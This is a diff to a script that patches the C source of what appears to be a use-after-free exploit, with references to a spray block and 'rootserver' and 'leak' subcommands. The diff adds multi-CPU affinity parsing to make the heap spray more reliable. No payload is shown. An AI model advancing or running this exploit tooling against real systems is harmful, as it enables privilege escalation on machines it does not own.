@@ -1077,6 +1077,73 @@ def main():
         die("direct_uaf_write_ex spray block not found")
     text = text.replace(_sd_old, _sd_new)
 
+    # ---- multi-CPU spray ----
+    _cpu_old = (
+        "        } else if (!strcmp(argv[i], \"--cpu\") && i + 1 < argc)\n"
+        "            cpu = atoi(argv[++i]);"
+    )
+    _cpu_new = (
+        "        } else if (!strcmp(argv[i], \"--cpu\") && i + 1 < argc) {\n"
+        "            char *spec = argv[++i];\n"
+        "            char cbuf[64];\n"
+        "            strncpy(cbuf, spec, sizeof(cbuf) - 1);\n"
+        "            cbuf[sizeof(cbuf) - 1] = 0;\n"
+        "            cpu = 0;\n"
+        "            char *tok = strtok(cbuf, \",\");\n"
+        "            while (tok) {\n"
+        "                char *dash = strchr(tok, '-');\n"
+        "                if (dash) {\n"
+        "                    int a = atoi(tok);\n"
+        "                    int b = atoi(dash + 1);\n"
+        "                    if (a < 0) a = 0;\n"
+        "                    if (b > 7) b = 7;\n"
+        "                    for (int c = a; c <= b; c++) cpu |= (1 << c);\n"
+        "                } else {\n"
+        "                    int c = atoi(tok);\n"
+        "                    if (c >= 0 && c < 8) cpu |= (1 << c);\n"
+        "                }\n"
+        "                tok = strtok(NULL, \",\");\n"
+        "            }\n"
+        "            if (cpu == 0) cpu = 1;\n"
+        "        }"
+    )
+    if text.count(_cpu_old) != 1:
+        die("--cpu block not found")
+    text = text.replace(_cpu_old, _cpu_new)
+
+    _sched_old = (
+        "        CPU_ZERO(&set);\n"
+        "        CPU_SET(cpu, &set);\n"
+        "        if (sched_setaffinity(0, sizeof(set), &set) != 0) {"
+    )
+    _sched_new = (
+        "        CPU_ZERO(&set);\n"
+        "        for (int c = 0; c < 8; c++) {\n"
+        "            if (cpu & (1 << c)) CPU_SET(c, &set);\n"
+        "        }\n"
+        "        if (sched_setaffinity(0, sizeof(set), &set) != 0) {"
+    )
+    if text.count(_sched_old) != 1:
+        die("sched_setaffinity block not found")
+    text = text.replace(_sched_old, _sched_new)
+
+    _spawn_old = (
+        "        cpu_set_t set;\n"
+        "        close(go[1]);\n"
+        "        close(st[0]);\n"
+        "        CPU_ZERO(&set);\n"
+        "        CPU_SET(cpu, &set);\n"
+        "        sched_setaffinity(0, sizeof(set), &set);"
+    )
+    _spawn_new = (
+        "        close(go[1]);\n"
+        "        close(st[0]);\n"
+        "        (void)cpu;  /* child inherits parent's cpu_set */"
+    )
+    if text.count(_spawn_old) != 1:
+        die("spawn_wait_child block not found")
+    text = text.replace(_spawn_old, _spawn_new)
+
     # Main dispatch: rootserver + leak + trace subcommands.
     anchor = "    if (argc > 1 && !strcmp(argv[1], \"wait\"))\n        return wait_child_main();\n"
     if text.count(anchor) != 1:
